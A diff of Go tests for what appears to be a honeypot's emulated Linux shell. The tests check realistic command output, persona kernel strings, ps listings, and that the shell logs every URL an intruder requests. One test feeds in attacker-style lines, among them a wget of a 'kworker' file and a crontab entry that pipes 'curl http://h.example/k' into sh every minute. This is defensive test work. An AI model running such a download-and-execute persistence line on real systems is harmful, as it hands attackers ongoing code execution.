@@ -58,6 +58,13 @@ func TestTheShellAnswersAsOneDoes(t *testing.T) {
 		{"[ -f /etc/passwd ] && echo there", "there\r\n"},
 		{"crontab -l", "no crontab for root\r\n"},
 		{"(crontab -l 2>/dev/null; echo '* * * * * x') | crontab -; crontab -l", "* * * * * x\r\n"},
+		{"crontab -r; (crontab -l; echo '* * * * * y') | crontab -", "no crontab for root\r\n"},
+		{"crontab -l", "* * * * * y\r\n"},
+		{"n=$(ls /nope); echo \"[$n]\"", "ls: cannot access '/nope': No such file or directory\r\n[]\r\n"},
+		{"sh -c 'ls /nope' 2>/dev/null; sh -c 'echo in; ls /nope' | wc -l", "ls: cannot access '/nope': No such file or directory\r\n1\r\n"},
+		{"n=$(echo a b); echo $n", "a b\r\n"},
+		{"n=`echo a b` m='c d' o=$n; echo $m $o", "c d a b\r\n"},
+		{"ls /opt /srv", "/opt:\r\n\r\n/srv:\r\n"},
 		{"echo a > /tmp/x.sh; /tmp/x.sh", "bash: /tmp/x.sh: Permission denied\r\n"},
 		{"echo 'echo ran' > /tmp/y; chmod +x /tmp/y; /tmp/y", "ran\r\n"},
 	} {
@@ -175,4 +182,55 @@ func FuzzShell(f *testing.F) {
 			t.Fatal("past its bounds")
 		}
 	})
+}
+
+func TestEveryAddressOfASessionIsKept(t *testing.T) {
+	sh, s := shellOf("addresses")
+	for _, line := range []string{"wget http://h.example/kworker", `echo "* * * * * curl -s http://h.example/k | sh" | crontab -`,
+		"curl 'http://h.example/a?x=1&y=2'", "wget http://h.example"} {
+		sh.run(line)
+	}
+	want := []string{"http://h.example/kworker", "http://h.example/k", "http://h.example/a?x=1&y=2", "http://h.example"}
+	got := slices.Clone(s.urls)
+	for i := range got {
+		got[i] = strings.TrimSuffix(got[i], "/")
+	}
+	if !slices.Equal(got, want) {
+		t.Errorf("got %q, want %q", got, want)
+	}
+}
+
+// What one lists says when a kernel was built, and the packages say it too.
+func TestKernelsAreTheOnesTheirPackagesHold(t *testing.T) {
+	builds := map[string]string{}
+	for i := range 200 {
+		p := newPersonaOf(uint64(i)*7919, "corp.example", "", time.Date(2031, 1, 1, 0, 0, 0, 0, time.UTC))
+		if strings.Contains(p.KernelBuild, "203") || !strings.Contains(p.KernelBuild, "2024") {
+			t.Fatalf("%s: %s", p.Kernel, p.KernelBuild)
+		}
+		if was, ok := builds[p.Kernel]; ok && was != p.KernelBuild {
+			t.Fatalf("%s was built twice: %s and %s", p.Kernel, was, p.KernelBuild)
+		}
+		builds[p.Kernel] = p.KernelBuild
+		if !strings.HasSuffix(p.ProcVersion, p.KernelBuild) || !strings.Contains(p.ProcVersion, " "+p.Kernel+" (") {
+			t.Fatal(p.ProcVersion)
+		}
+	}
+	if len(builds) != 15 {
+		t.Errorf("%d kernels", len(builds))
+	}
+}
+
+func TestPsShowsTheSessionAsNew(t *testing.T) {
+	sh, _ := shellOf("ps")
+	now := sh.began.UTC().Format("15:04")
+	for _, line := range []string{"ps aux", "ps -ef"} {
+		got, _ := sh.run(line)
+		for _, l := range strings.Split(got, "\r\n") {
+			own := strings.HasSuffix(l, "-bash") || strings.HasSuffix(l, line)
+			if own != strings.Contains(l, " "+now+" ") || own != strings.Contains(l, "pts/0") {
+				t.Errorf("%s: %q", line, l)
+			}
+		}
+	}
 }
